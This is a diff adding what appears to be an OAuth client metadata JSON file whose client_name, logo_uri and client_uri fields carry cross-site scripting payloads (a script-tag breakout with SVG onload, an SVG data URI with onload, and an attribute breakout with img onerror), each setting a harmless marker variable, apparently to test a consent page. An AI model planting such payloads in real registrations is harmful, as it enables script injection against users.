@@ -1,0 +1,15 @@
+{
+  "client_id": "https://cdn.jsdelivr.net/gh/neo-vercel-1223/neo-43d6-cimd@main/bc2.json",
+  "client_name": "</script><svg/onload=window.__bc2=1>",
+  "logo_uri": "data:image/svg+xml,<svg xmlns=\"http://www.w3.org/2000/svg\" onload=\"window.__bc2=2\"></svg>",
+  "client_uri": "https://example.com/x\"><img src=x onerror=window.__bc2=3>",
+  "redirect_uris": [
+    "https://example.com/cb"
+  ],
+  "grant_types": [
+    "authorization_code",
+    "refresh_token"
+  ],
+  "token_endpoint_auth_method": "none",
+  "scope": "openid"
+}
